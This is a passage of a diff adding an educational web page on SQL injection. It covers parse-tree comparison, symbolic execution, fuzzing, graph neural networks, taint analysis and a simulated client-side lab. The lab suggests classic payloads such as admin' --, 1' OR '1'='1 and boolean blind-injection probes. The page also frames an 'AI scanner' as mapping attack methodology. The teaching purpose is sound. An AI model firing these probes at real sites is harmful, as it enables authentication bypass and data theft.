+          <p class="text-xs text-slate-500 mt-3">The user input sits in a <strong class="text-white">Literal</strong> leaf node — pure data, no structural impact.</p>
+        </div>
+
+        <!-- Right — Mutated AST -->
+        <div class="ast-box border-red-800/40">
+          <div class="flex items-center gap-2 mb-4">
+            <span class="w-6 h-6 rounded bg-red-500/20 flex items-center justify-center text-red-400 text-xs font-bold">&#9888;</span>
+            <h3 class="text-sm font-bold text-white">Mutated AST</h3>
+          </div>
+          <div class="text-xs font-mono leading-loose text-slate-300">
+            <div class="node bg-green-900/30 text-green-300 border border-green-700/40">SELECT</div><br>
+            &nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> <span class="text-slate-400">TargetList</span><br>
+            &nbsp;&nbsp;&nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> <span class="text-slate-400">ColumnRef</span> <span class="text-white">*</span><br>
+            &nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> <span class="text-slate-400">RelationExpr</span> <span class="text-white">users</span><br>
+            &nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> <span class="text-slate-400">WhereClause</span><br>
+            &nbsp;&nbsp;&nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> <span class="text-slate-400">Comparison</span><br>
+            &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> ColumnRef <span class="text-white">username</span><br>
+            &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> Operator <span class="text-[#06b6d4]">=</span><br>
+            &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> <span class="node bg-green-900/20 text-green-300 border border-green-800/30">Literal 'admin'</span><br>
+            &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> <span class="node bg-red-900/40 text-red-300 border border-red-700/50">Comment ' --'</span><br>
+            &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="text-slate-600">&#9492;</span> <span class="node bg-red-900/40 text-red-300 border border-red-700/50">UnaryOp ' AND password = '''</span>
+          </div>
+          <p class="text-xs text-slate-500 mt-3">The input injected additional <strong class="text-red-400">structural nodes</strong>: a Comment node and a dangling UnaryOp. The tree topology <em>changed</em>.</p>
+        </div>
+      </div>
+
+      <!-- Concluding statement -->
+      <div class="mt-10 max-w-2xl mx-auto bg-[#06b6d4]/10 border border-[#06b6d4]/30 rounded-2xl p-6 text-center glow-cyan">
+        <p class="text-lg md:text-xl font-bold text-[#06b6d4]">
+          &#9889; Mathematical Certainty of Injection
+        </p>
+        <p class="text-sm text-slate-400 mt-2 leading-relaxed">
+          By comparing the AST of the intended query against the AST produced after input substitution,
+          an analyser can determine with <strong class="text-white">mathematical certainty</strong> whether the user
+          input altered the parse-tree structure — without relying on error messages, timing side-channels,
+          or boolean oracle observations. If the trees diverge, injection has occurred.
+        </p>
+      </div>
+    </div>
+  </section>
+
+  <!-- ═══════════════════════════════════════════════════════════════════════
+       FRONTIER RESEARCH DIVIDER
+       ═══════════════════════════════════════════════════════════════════════ -->
+  <div class="py-16 fade-in">
+    <div class="divider-advanced">
+      <span class="text-xs font-bold tracking-[.3em] uppercase text-[#06b6d4]">Frontier Research</span>
+    </div>
+    <p class="text-center text-xs text-slate-500 mt-2">Cutting-edge academic and industrial techniques</p>
+  </div>
+
+  <!-- ════════════════════ SECTION 10 — SYMBOLIC EXECUTION ════════════════════ -->
+  <section id="symbolic" class="max-w-6xl mx-auto px-4 py-20 md:py-28 fade-in">
+    <div class="text-center mb-14">
+      <span class="text-xs font-bold tracking-[.2em] uppercase text-[#06b6d4]">Section 10</span>
+      <h2 class="text-3xl md:text-4xl font-bold text-white mt-2">Symbolic Execution <span class="text-[#22c55e]">(Concolic Testing)</span></h2>
+      <p class="text-slate-400 mt-2 max-w-xl mx-auto">Treating inputs as symbolic variables rather than concrete values — exploring every code path mathematically.</p>
+    </div>
+
+    <div class="grid md:grid-cols-5 gap-6 items-start">
+      <!-- Left: explanation -->
+      <div class="md:col-span-2 bg-slate-800/40 border border-slate-700/60 rounded-2xl p-6">
+        <h3 class="text-sm font-bold text-white flex items-center gap-2">
+          <span class="text-[#06b6d4] font-mono">&alpha;-Path &rarr;</span> Concolic Walk
+        </h3>
+        <p class="text-sm text-slate-400 mt-3 leading-relaxed">
+          Symbolic execution replaces concrete user inputs with <strong class="text-white">symbolic variables</strong>
+          (<span class="text-[#22c55e] font-mono">&alpha;</span>). The analyser explores all branches
+          of the program simultaneously, building a <strong class="text-white">path constraint</strong>
+          for each execution path.
+        </p>
+        <p class="text-sm text-slate-400 mt-3 leading-relaxed">
+          When a path reaches a SQL query sink, the accumulated constraints are sent to an
+          <strong class="text-white">SMT solver</strong> (Z3, CVC5), which computes the exact concrete
+          input needed to traverse that vulnerable path — no guesswork, no brute force.
+        </p>
+        <div class="mt-4 text-xs text-slate-500 bg-slate-800/60 rounded-lg p-3 border border-slate-700">
+          <span class="text-slate-400">Tools:</span> KLEE, Angr, Triton, Sydr
+        </div>
+      </div>
+
+      <!-- Right: Branching tree diagram -->
+      <div class="md:col-span-3 bg-slate-800/40 border border-slate-700/60 rounded-2xl p-6">
+        <h4 class="text-xs font-bold text-slate-400 mb-5 text-center font-mono">Branching Execution Tree</h4>
+        <div class="sym-tree">
+
+          <!-- Root -->
+          <div class="level">
+            <div class="sym-node alpha">
+              <span class="math">&alpha;</span>
+              <span class="sym-label">user input</span>
+            </div>
+          </div>
+
+          <div class="sym-join"></div>
+
+          <!-- Branch 1 -->
+          <div class="level" style="justify-content:space-around">
+            <div class="sym-node" style="border-color:#06b6d4">
+              <span class="text-[#06b6d4]">if</span> strlen(<span class="math" style="font-size:.8rem">&alpha;</span>) &lt; 5
+            </div>
+            <div class="sym-node" style="border-color:#f59e0b">
+              <span class="text-amber-400">if</span> strlen(<span class="math" style="font-size:.8rem">&alpha;</span>) &ge; 5
+            </div>
+          </div>
+
+          <!-- Sub-branches -->
+          <div class="level" style="justify-content:space-around">
+            <div class="sym-node alpha" style="min-width:100px">
+              <span class="math">&alpha;</span><sub>short</sub>
+              <span class="sym-label">path A</span>
+            </div>
+            <div class="sym-node alpha" style="min-width:100px;border-color:#06b6d4">
+              <span class="math">&alpha;</span><sub>mid</sub>
+              <span class="sym-label">path B</span>
+            </div>
+            <div class="sym-node alpha" style="min-width:100px">
+              <span class="math">&alpha;</span><sub>long</sub>
+              <span class="sym-label">path C</span>
+            </div>
+          </div>
+
+          <div class="sym-join"></div>
+
+          <!-- SMT Solver -->
+          <div style="display:flex;justify-content:center;width:100%">
+            <div class="sym-node smt" style="min-width:140px;padding:.7rem 1.2rem">
+              <svg class="w-5 h-5 mx-auto mb-1 text-[#06b6d4]" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24"><rect x="4" y="4" width="16" height="16" rx="2"/><path d="M9 9h6v6H9z"/><path d="M12 7v10M7 12h10"/></svg>
+              <span style="color:#06b6d4;font-weight:700;font-size:.75rem">SMT Solver</span>
+              <span class="sym-label" style="font-size:.55rem">Z3 / CVC5</span>
+            </div>
+          </div>
+        </div>
+
+        <!-- Callout -->
+        <div class="mt-5 bg-[#06b6d4]/10 border border-[#06b6d4]/30 rounded-xl p-3 text-center">
+          <p class="text-xs text-[#06b6d4] font-bold">&#9654; Exact Mathematical Input</p>
+          <p class="text-xs text-slate-400 mt-1">
+            The SMT solver outputs the <strong class="text-white">precise string</strong> that satisfies all path
+            constraints and reaches the SQLi sink — a mathematically guaranteed proof-of-concept payload.
+          </p>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ════════════════════ SECTION 11 — COVERAGE-GUIDED FUZZING ════════════════════ -->
+  <section id="fuzzing" class="bg-slate-900/60 border-y border-slate-800 py-20 md:py-28 fade-in">
+    <div class="max-w-6xl mx-auto px-4">
+      <div class="text-center mb-14">
+        <span class="text-xs font-bold tracking-[.2em] uppercase text-[#06b6d4]">Section 11</span>
+        <h2 class="text-3xl md:text-4xl font-bold text-white mt-2">Coverage-Guided Fuzzing <span class="text-[#22c55e]">with Grammar Mutation</span></h2>
+        <p class="text-slate-400 mt-2 max-w-xl mx-auto">An evolutionary feedback loop that discovers injection paths by maximising code coverage.</p>
+      </div>
+
+      <div class="max-w-2xl mx-auto space-y-3">
+
+        <!-- Step 1 -->
+        <div class="fuzz-step">
+          <div class="fuzz-num bg-green-500/20 text-[#22c55e] border border-[#22c55e]/30">1</div>
+          <div class="fuzz-body">
+            <h4 class="text-sm font-bold text-white">Input Generation</h4>
+            <p class="text-xs text-slate-400 mt-1">The fuzzer generates test cases from a seed corpus, applying random bit flips, dictionary tokens, and <strong class="text-white">grammar rules</strong> derived from SQL language specifications.</p>
+            <div class="mt-2 flex flex-wrap gap-2">
+              <span class="tech-badge">AFL++</span>
+              <span class="tech-badge">LibFuzzer</span>
+              <span class="tech-badge">Honggfuzz</span>
+            </div>
+          </div>
+        </div>
+
+        <!-- Step 2 -->
+        <div class="fuzz-step">
+          <div class="fuzz-num bg-cyan-500/20 text-[#06b6d4] border border-[#06b6d4]/30">2</div>
+          <div class="fuzz-body">
+            <h4 class="text-sm font-bold text-white">Instrumentation</h4>
+            <p class="text-xs text-slate-400 mt-1">The target binary or interpreter is compiled with <strong class="text-white">code hooks</strong> that record every basic block, edge transition, and function call executed during each test case.</p>
+            <div class="code-block text-[.65rem] !p-2 mt-2">
+              <span class="cm">// Compiler-inserted hook</span><br>
+              <span class="kw">__sanitizer_cov_trace_pc_guard</span>(<span class="var">uint32_t</span> *guard); <span class="cm">// &larr; per-block counter</span>
+            </div>
+          </div>
+        </div>
+
+        <!-- Step 3 -->
+        <div class="fuzz-step">
+          <div class="fuzz-num bg-amber-500/20 text-amber-400 border border-amber-500/30">3</div>
+          <div class="fuzz-body">
+            <h4 class="text-sm font-bold text-white">Coverage Comparison</h4>
+            <p class="text-xs text-slate-400 mt-1">Each input is scored by how many new basic blocks or edges it unlocks. <strong class="text-white">Higher coverage = closer to the vulnerability.</strong></p>
+            <div class="mt-2 space-y-2">
+              <div>
+                <div class="flex justify-between text-[.6rem] text-slate-500 mb-0.5">
+                  <span>Input A: <span class="text-slate-300">admin'</span></span>
+                  <span>10 lines executed</span>
+                </div>
+                <div class="cov-bar"><div class="cov-fill bg-slate-600" style="width:20%">20%</div></div>
+              </div>
+              <div>
+                <div class="flex justify-between text-[.6rem] text-slate-500 mb-0.5">
+                  <span>Input B: <span class="text-[#22c55e]">1' OR '1'='1</span></span>
+                  <span class="text-[#22c55e] font-bold">12 lines — NEW PATH!</span>
+                </div>
+                <div class="cov-bar"><div class="cov-fill bg-[#22c55e]" style="width:35%">35%</div></div>
+              </div>
+            </div>
+            <div class="mt-2 bg-[#22c55e]/10 border border-[#22c55e]/30 rounded-lg p-2.5 text-center">
+              <span class="text-[.65rem] text-[#22c55e] font-bold">&#9654; Input B selected for mutation — new SQL parser branch discovered</span>
+            </div>
+          </div>
+        </div>
+
+        <!-- Step 4 -->
+        <div class="fuzz-step">
+          <div class="fuzz-num bg-green-500/20 text-[#22c55e] border border-[#22c55e]/30">4</div>
+          <div class="fuzz-body">
+            <h4 class="text-sm font-bold text-white">Mutation &amp; Seeding</h4>
+            <p class="text-xs text-slate-400 mt-1">High-coverage inputs are recombined and mutated using <strong class="text-white">ANTLR grammar rules</strong> — token-level mutations that respect SQL syntax while injecting malicious fragments. The cycle repeats.</p>
+            <div class="mt-2 flex flex-wrap gap-2">
+              <span class="tech-badge">ANTLR4</span>
+              <span class="tech-badge">Grammar Mutator</span>
+              <span class="tech-badge">Superion</span>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ════════════════════ SECTION 12 — GNNs ON CPGs ════════════════════ -->
+  <section id="gnn" class="max-w-6xl mx-auto px-4 py-20 md:py-28 fade-in">
+    <div class="text-center mb-14">
+      <span class="text-xs font-bold tracking-[.2em] uppercase text-[#06b6d4]">Section 12</span>
+      <h2 class="text-3xl md:text-4xl font-bold text-white mt-2">Graph Neural Networks <span class="text-[#22c55e]">on CPGs</span></h2>
+      <p class="text-slate-400 mt-2 max-w-xl mx-auto">Teaching deep learning to read source code the way a human reads a map — by understanding structure, not just text.</p>
+    </div>
+
+    <!-- 3-step pipeline -->
+    <div class="flex flex-col md:flex-row items-start gap-3 md:gap-2 mb-10">
+      <div class="pipe-box">
+        <svg class="w-8 h-8 mx-auto mb-2 text-[#f59e0b]" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24"><path d="M10 20l4-16m4 4l4 4-4 4M6 16l-4-4 4-4"/></svg>
+        <h4 class="text-sm font-bold text-white">Raw Source Code</h4>
+        <p class="text-[.6rem] text-slate-500 mt-1">PHP / Java / C# files</p>
+      </div>
+      <svg class="pipe-arrow hidden md:block" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24" style="margin-top:1.5rem"><path d="M5 12h14M12 5l7 7-7 7"/></svg>
+      <svg class="w-5 h-5 text-[#22c55e] mx-auto md:hidden" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M19 14l-7 7m0 0l-7-7m7 7V3"/></svg>
+
+      <div class="pipe-box border-[#22c55e]/40 glow-border-green flex-1">
+        <svg class="w-8 h-8 mx-auto mb-2 text-[#22c55e]" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24"><path d="M4 7h16M4 12h16M4 17h16"/><circle cx="7" cy="7" r="1"/><circle cx="12" cy="12" r="1"/><circle cx="7" cy="17" r="1"/></svg>
+        <h4 class="text-sm font-bold text-white">Code Property Graph</h4>
+        <p class="text-[.6rem] text-slate-500 mt-1">Neo4j multi-graph</p>
+        <div class="mt-2 flex flex-wrap justify-center gap-1.5">
+          <span class="pill-tag">AST</span>
+          <span class="pill-tag">CFG</span>
+          <span class="pill-tag">DFG</span>
+          <span class="pill-tag">PDG</span>
+        </div>
+      </div>
+      <svg class="pipe-arrow hidden md:block" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24" style="margin-top:1.5rem"><path d="M5 12h14M12 5l7 7-7 7"/></svg>
+      <svg class="w-5 h-5 text-[#22c55e] mx-auto md:hidden" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M19 14l-7 7m0 0l-7-7m7 7V3"/></svg>
+
+      <div class="pipe-box border-[#06b6d4]/40 glow-cyan">
+        <svg class="w-8 h-8 mx-auto mb-2 text-[#06b6d4]" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24"><path d="M12 3c-4.97 0-9 4.03-9 9s4.03 9 9 9 9-4.03 9-9-4.03-9-9-9z"/><path d="M9 12l2 2 4-4"/></svg>
+        <h4 class="text-sm font-bold text-white">Graph Neural Network</h4>
+        <p class="text-[.6rem] text-slate-500 mt-1">Deep learning on graphs</p>
+      </div>
+    </div>
+
+    <!-- Explanation -->
+    <div class="max-w-3xl mx-auto bg-slate-800/40 border border-slate-700/60 rounded-2xl p-6">
+      <p class="text-sm text-slate-400 leading-relaxed">
+        A <strong class="text-white">GNN</strong> takes the CPG as input and learns a <strong class="text-white">vector representation</strong>
+        (embedding) for every node in the graph. By propagating information along edges — data flow,
+        control flow, syntax parent — the network builds a high-dimensional understanding of how
+        data moves through the codebase.
+      </p>
+      <p class="text-sm text-slate-400 mt-3 leading-relaxed">
+        When trained on labelled vulnerability datasets, the GNN can recognise SQLi patterns across
+        <strong class="text-white">microservice boundaries</strong>, in different programming languages,
+        and through complex data transformations that would defeat regex-based SAST or even
+        traditional taint analysis. The model sees the <em class="text-[#22c55e] not-italic">shape</em> of the vulnerability,
+        not its textual signature.
+      </p>
+      <div class="mt-4 text-xs text-slate-500 bg-slate-800/60 rounded-lg p-3 border border-slate-700">
+        <span class="text-slate-400">Research:</span> Devign, ReVeal, IVDetect, LineVul — all use GNNs on CPGs to detect SQLi and other injection flaws at the function and cross-function level.
+      </div>
+    </div>
+  </section>
+
+  <!-- ════════════════════ SECTION 13 — RUNTIME TAINT ANALYSIS ════════════════════ -->
+  <section id="taint" class="bg-slate-900/60 border-y border-slate-800 py-20 md:py-28 fade-in">
+    <div class="max-w-6xl mx-auto px-4">
+      <div class="text-center mb-14">
+        <span class="text-xs font-bold tracking-[.2em] uppercase text-[#06b6d4]">Section 13</span>
+        <h2 class="text-3xl md:text-4xl font-bold text-white mt-2">Runtime Binary / Interpreter Taint Analysis</h2>
+        <p class="text-slate-400 mt-2 max-w-xl mx-auto">Tracking data at the hardware and interpreter level — every byte, every register, every opcode.</p>
+      </div>
+
+      <!-- Memory blocks -->
+      <div class="bg-[#0a1628] border border-slate-700/60 rounded-2xl p-6 mb-6 max-w-4xl mx-auto">
+        <h4 class="text-xs font-bold text-slate-400 mb-4 text-center font-mono">Hardware-Level Memory View</h4>
+
+        <!-- Taint track row -->
+        <div class="taint-track">
+          <div class="mem-block taint-highlight">
+            <span class="addr">0x7ffe12a0</span>
+            <span class="label">Network Socket</span>
+            <span class="mt-1"><span class="taint-bit">TAINT</span></span>
+          </div>
+          <span class="taint-arrow">&rarr;</span>
+          <div class="mem-block">
+            <span class="addr">0x7ffe12a8</span>
+            <span class="label">Encryption</span>
+          </div>
+          <span class="taint-arrow">&rarr;</span>
+          <div class="mem-block">
+            <span class="addr">0x7ffe12b0</span>
+            <span class="label">Decryption</span>
+          </div>
+          <span class="taint-arrow">&rarr;</span>
+          <div class="mem-block">
+            <span class="addr">0x7ffe1300</span>
+            <span class="label">50 Internal Registers</span>
+          </div>
+          <span class="taint-arrow">&rarr;</span>
+          <div class="mem-block taint-alert">
+            <span class="addr">0x7ffe1a40</span>
+            <span class="label">Database Driver</span>
+            <span class="mt-1"><span class="taint-bit" style="background:#ef4444">TAINT</span></span>
+          </div>
+
+          <!-- Optional sanitization block (show as bypassed) -->
+          <div style="width:100%;display:flex;justify-content:center;margin-top:.75rem">
+            <div class="mem-block sanitization-block" style="opacity:.5">
+              <span class="addr">[BYPASSED]</span>
+              <span class="label">Sanitization</span>
+              <span class="block text-[.5rem] text-amber-600">never reached</span>
+            </div>
+          </div>
+        </div>
+
+        <div class="flex items-center justify-center gap-3 mt-4 text-[.65rem] text-slate-500">
+          <span class="inline-block w-2.5 h-2.5 rounded-full bg-[#22c55e]"></span> Taint origin
+          <span class="inline-block w-2.5 h-2.5 rounded-full bg-[#ef4444] animate-pulse"></span> Taint reaches sink
+          <span class="inline-block w-2.5 h-2.5 rounded-full bg-[#f59e0b]/50"></span> Sanitization missed
+        </div>
+      </div>
+
+      <!-- Alert box -->
+      <div class="max-w-2xl mx-auto bg-red-900/20 border border-red-800/40 rounded-2xl p-6 text-center">
+        <span class="text-2xl">&#9888;&#65039;</span>
+        <p class="text-lg font-bold text-red-400 mt-1">Hardware-Level Alert</p>
+        <p class="text-sm text-slate-400 mt-2 leading-relaxed">
+          The taint bit, originating at the <strong class="text-white">network socket</strong>, propagated
+          through encryption, decryption, and <strong class="text-white">50 internal registers</strong>
+          without encountering a sanitisation operation. It reached the
+          <strong class="text-white">database driver</strong> — the execution sink.
+          <span class="text-red-400 font-bold"> SQL injection confirmed at the binary level.</span>
+          No source code required.
+        </p>
+      </div>
+
+      <!-- Zend opcode note -->
+      <div class="max-w-2xl mx-auto mt-6 bg-[#0b1120] border border-slate-700 rounded-xl p-4">
+        <div class="flex items-center gap-3">
+          <svg class="w-5 h-5 text-[#06b6d4] flex-shrink-0" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24"><path d="M14 2H6a2 2 0 00-2 2v16a2 2 0 002 2h12a2 2 0 002-2V8z"/><polyline points="14 2 14 8 20 8"/></svg>
+          <div>
+            <span class="text-xs text-white font-bold">Zend Engine Opcode Tracking</span>
+            <p class="text-[.65rem] text-slate-400 mt-0.5">
+              In PHP, the Zend VM compiles scripts into <strong class="text-white">opcodes</strong>
+              (<code class="text-[#22c55e]">ZEND_ASSIGN</code>, <code class="text-[#22c55e]">ZEND_CONCAT</code>,
+              <code class="text-[#22c55e]">ZEND_DO_FCALL</code>). A taint-aware opcode handler
+              can flag when a tainted string is passed to <code class="text-white">PDO::query()</code>
+              at the VM level — before any database connection is made.
+            </p>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ═══════════════════════════════════════════════════════════════════════
+       LIVE SQLi SIMULATION LAB
+       ═══════════════════════════════════════════════════════════════════════ -->
+  <section id="lab" class="max-w-5xl mx-auto px-4 py-20 md:py-28 fade-in">
+    <div class="text-center mb-10">
+      <span class="text-xs font-bold tracking-[.2em] uppercase text-[#22c55e]">Interactive Lab</span>
+      <h2 class="text-3xl md:text-4xl font-bold text-white mt-2">Live SQLi Simulation Lab</h2>
+
+      <!-- Simulated environment banner -->
+      <div class="inline-flex items-center gap-2 mt-4 bg-[#22c55e]/10 border border-[#22c55e]/30 rounded-xl px-4 py-2">
+        <span class="text-lg">&#9889;</span>
+        <span class="text-xs text-[#22c55e] font-bold">SIMULATED ENVIRONMENT — 100% Client-Side — No real databases are harmed.</span>
+      </div>
+    </div>
+
+    <div class="sim-lab p-0 md:p-1">
+      <!-- Terminal chrome -->
+      <div class="terminal-header">
+        <span class="dot red"></span>
+        <span class="dot yellow"></span>
+        <span class="dot green"></span>
+        <span class="text-[.6rem] text-slate-600 ml-2">sqli_lab@playground:~/challenges</span>
+      </div>
+
+      <div class="p-4 md:p-6 space-y-10">
+
+        <!-- ════════════════════ CHALLENGE 1 ════════════════════ -->
+        <div>
+          <div class="flex items-center gap-2 mb-4">
+            <span class="text-[#22c55e] font-bold text-sm">01</span>
+            <span class="text-white font-bold text-sm">Classic Auth Bypass</span>
+            <span class="text-[.55rem] text-slate-600 border border-slate-800 rounded-full px-2 py-0.5">In-Band SQLi</span>
+          </div>
+
+          <div class="grid md:grid-cols-2 gap-4">
+            <!-- Login form -->
+            <div>
+              <form id="challenge1Form" class="space-y-3" autocomplete="off">
+                <div>
+                  <label class="text-[.6rem] text-slate-500 block mb-1">Username</label>
+                  <input id="ch1User" type="text" class="input-field" placeholder="Enter username..." value="admin">
+                </div>
+                <div>
+                  <label class="text-[.6rem] text-slate-500 block mb-1">Password</label>
+                  <input id="ch1Pass" type="text" class="input-field" placeholder="Enter password..." value="password123">
+                </div>
+                <button type="submit" class="btn-green w-full">Login</button>
+              </form>
+
+              <!-- Result banner -->
+              <div id="ch1Result" class="result-banner denied hidden mt-3"></div>
+            </div>
+
+            <!-- SQL visualizer -->
+            <div>
+              <div class="text-[.6rem] text-slate-600 mb-1">Backend SQL Query Visualizer</div>
+              <div id="ch1Visualizer" class="visualizer">
+                <span class="text-slate-600">Waiting for input...</span>
+              </div>
+              <div class="mt-2 flex flex-wrap gap-2 text-[.55rem] text-slate-600">
+                <span class="border border-slate-800 rounded px-2 py-0.5">Try: <code class="text-[#22c55e]">admin' --</code></span>
+                <span class="border border-slate-800 rounded px-2 py-0.5">Try: <code class="text-[#22c55e]">'</code></span>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <div class="divider-lab"></div>
+
+        <!-- ════════════════════ CHALLENGE 2 ════════════════════ -->
+        <div>
+          <div class="flex items-center gap-2 mb-4">
+            <span class="text-[#22c55e] font-bold text-sm">02</span>
+            <span class="text-white font-bold text-sm">Blind SQLi Logic Tester</span>
+            <span class="text-[.55rem] text-slate-600 border border-slate-800 rounded-full px-2 py-0.5">Boolean-Based Blind SQLi</span>
+          </div>
+
+          <div class="grid md:grid-cols-2 gap-4">
+            <!-- Lookup form -->
+            <div>
+              <form id="challenge2Form" class="space-y-3" autocomplete="off">
+                <div>
+                  <label class="text-[.6rem] text-slate-500 block mb-1">Product ID</label>
+                  <input id="ch2Input" type="text" class="input-field" placeholder='e.g. 1, 1 AND 1=1, 1 AND 1=2' value="1">
+                </div>
+                <button type="submit" class="btn-green w-full">Search</button>
+              </form>
+
+              <div class="mt-4">
+                <div class="text-[.6rem] text-slate-600 mb-1">Product Result</div>
+                <div id="ch2Product" class="product-box">
+                  <span class="text-slate-500">Enter an ID and click Search</span>
+                </div>
+              </div>
+
+              <!-- Hidden confirmed badge -->
+              <div id="ch2Badge" class="badge-slide mt-3">
+                <div class="result-banner confirmed">
+                  &#9889; Vulnerability Confirmed!<br>
+                  <span class="text-[.6rem] font-normal">The application responded differently to True vs False logic. This is susceptible to Blind SQL Injection.</span>
+                </div>
+              </div>
+
+              <div class="mt-2 flex flex-wrap gap-2 text-[.55rem] text-slate-600">
+                <span class="border border-slate-800 rounded px-2 py-0.5">Try: <code class="text-[#06b6d4]">1 AND 1=1</code></span>
+                <span class="border border-slate-800 rounded px-2 py-0.5">Try: <code class="text-[#06b6d4]">1 AND 1=2</code></span>
+              </div>
+            </div>
+
+            <!-- Explanation area -->
+            <div>
+              <div class="text-[.6rem] text-slate-600 mb-1">Boolean Logic Analyzer</div>
+              <div id="ch2Analysis" class="visualizer">
+                <span class="text-slate-600">Submit a query to see the boolean analysis...</span>
+              </div>
+              <div class="mt-2 text-[.55rem] text-slate-600 leading-relaxed">
+                <span class="text-[#22c55e]">&#9654;</span> Tip: Compare <code class="text-white">1 AND 1=1</code> (True) vs <code class="text-white">1 AND 1=2</code> (False). Different results = Blind SQLi confirmed.
+              </div>
+            </div>
+          </div>
+        </div>
+
+      </div>
+    </div>
+  </section>
+
+  <!-- ═══════════════════════════════════════════════════════════════════════
+       AI SQLi SCANNER SIMULATOR
+       ═══════════════════════════════════════════════════════════════════════ -->
+  <section id="ai-scanner" class="max-w-5xl mx-auto px-4 py-20 md:py-28 fade-in">
+    <div class="text-center mb-8">
+      <span class="text-xs font-bold tracking-[.2em] uppercase text-[#06b6d4]">AI Simulation</span>
+      <h2 class="text-3xl md:text-4xl font-bold text-white mt-2">AI SQLi Scanner Simulator</h2>
+      <p class="text-slate-400 mt-2 text-sm max-w-xl mx-auto">Watch how an automated AI scanner dissects a URL and tests it for SQL injection — step by step.</p>
+
+      <!-- Warning banner -->
+      <div class="inline-flex items-center gap-2 mt-4 bg-amber-500/15 border border-amber-500/40 rounded-xl px-4 py-2.5 max-w-xl mx-auto">
+        <span class="text-amber-400 text-lg">&#9888;&#65039;</span>
+        <span class="text-[.65rem] text-amber-300 font-bold">Educational Simulator Only — This does not perform real external scans, but maps out the exact attack methodology an AI would use against this URL structure.</span>
+      </div>
+    </div>
+
+    <!-- Command Center -->
+    <div class="ai-scan">
+      <div class="scan-header">
+        <svg class="w-4 h-4 text-[#06b6d4]" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><circle cx="12" cy="12" r="3"/><path d="M22 12c0 5.523-4.477 10-10 10S2 17.523 2 12 6.477 2 12 2s10 4.477 10 10z"/></svg>
+        <span class="text-[.6rem] text-slate-500">ai_scanner@command_center:~/analysis</span>
+      </div>
+
+      <div class="p-4 md:p-6">
+        <!-- Search bar -->
+        <div class="scan-bar-wrap">
+          <svg class="w-4 h-4 text-slate-600 flex-shrink-0" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><circle cx="11" cy="11" r="7"/><path d="M21 21l-4.35-4.35"/></svg>
+          <input id="aiUrlInput" type="text" class="scan-input" placeholder="Paste a URL to analyze (e.g., http://example.com/news.php?id=5)" value="http://localhost/news.php?id=5&cat=3">
+          <button id="aiScanBtn" class="scan-btn">Analyze Target</button>
+        </div>
+
+        <!-- Error message -->
+        <div id="aiError" class="text-red-400 text-[.7rem] mt-2 hidden"></div>
+
+        <!-- Analysis Report (hidden initially) -->
+        <div id="aiReport" class="hidden mt-6 space-y-5">
+
+          <!-- Phase 1 -->
+          <div id="aiPhase1" class="report-step">
+            <div class="flex items-center gap-2 mb-2">
+              <span class="phase-tag bg-cyan-500/15 text-[#06b6d4] border border-[#06b6d4]/30">PHASE 1</span>
+              <span class="text-white text-xs font-bold">Target Profiling</span>
+            </div>
+            <div id="aiPhase1Body" class="text-[.72rem] text-slate-400 leading-relaxed"></div>
+          </div>
+
+          <!-- Phase 2 -->
+          <div id="aiPhase2" class="report-step">
+            <div class="flex items-center gap-2 mb-2">
+              <span class="phase-tag bg-green-500/15 text-[#22c55e] border border-[#22c55e]/30">PHASE 2</span>
+              <span class="text-white text-xs font-bold">Vector Selection</span>
+            </div>
+            <div id="aiPhase2Body" class="text-[.72rem] text-slate-400 leading-relaxed"></div>
+          </div>
+
+          <!-- Phase 3 -->
+          <div id="aiPhase3" class="report-step">
+            <div class="flex items-center gap-2 mb-2">
+              <span class="phase-tag bg-amber-500/15 text-amber-400 border border-amber-500/30">PHASE 3</span>
+              <span class="text-white text-xs font-bold">Simulated Payload Execution Log</span>
+            </div>
+            <div id="aiPhase3Body" class="bg-[#050505] border border-[#121212] rounded-lg p-3 space-y-0"></div>
+          </div>
+
+          <!-- Phase 4 -->
+          <div id="aiPhase4" class="report-step">
+            <div class="flex items-center gap-2 mb-2">
+              <span class="phase-tag bg-cyan-500/15 text-[#06b6d4] border border-[#06b6d4]/30">PHASE 4</span>
+              <span class="text-white text-xs font-bold">How It Finds The Bug</span>
+            </div>
+            <div id="aiPhase4Body" class="text-[.72rem] text-slate-400 leading-relaxed"></div>
+          </div>
+
+          <!-- Phase 5 -->
+          <div id="aiPhase5" class="report-step">
+            <div class="flex items-center gap-2 mb-2">
+              <span class="phase-tag bg-green-500/15 text-[#22c55e] border border-[#22c55e]/30">PHASE 5</span>
+              <span class="text-white text-xs font-bold">Simulated Verdict</span>
+            </div>
+            <div id="aiPhase5Body" class="verdict-box"></div>
+          </div>
+
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ════════════════════ INTERACTIVE OUTRO ════════════════════ -->
+  <section class="max-w-4xl mx-auto px-4 py-20 md:py-28 text-center fade-in">
